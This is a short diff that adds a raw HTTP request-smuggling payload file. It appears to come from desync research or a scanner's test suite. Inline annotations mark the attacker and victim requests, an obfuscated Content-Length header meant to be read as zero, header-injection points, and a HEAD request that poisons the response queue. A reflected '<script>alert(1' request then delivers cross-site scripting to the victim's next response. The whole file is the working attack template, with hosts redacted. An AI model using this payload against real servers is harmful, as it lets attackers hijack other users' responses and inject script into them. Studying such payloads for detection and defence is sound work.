@@ -1,0 +1,20 @@
+{[!!!attacker!!!]POST /null HTTP/1.1
+Host: <redacted>
+Content-length:
+ 42[!!!hidden - obfuscated - interpret 0 content length!!!]
+
+}[!!!recv early response 1!!!]{[!!!attacker!!!]GET /aa HTTP/1.1
+Content-Length: 82[!!!visible!!!]
+X: yGet/bb HTTP/1.1
+Host: <redacted>
+????: ??????[!!!inject headers!!!]
+
+HEAD /index.asp HTTP/1.1
+Host: <redacted>
+
+GET /?<script>alert(1 HTTP/1.1
+X: y}[!!!recv response 2 here!!!]{[!!!victim!!!]GET /index.asp HTTP/1.1
+Host: <redacted>
+????: ??????[!!!inject headers!!!]
+
+}[!!!recv response 3!!!]{
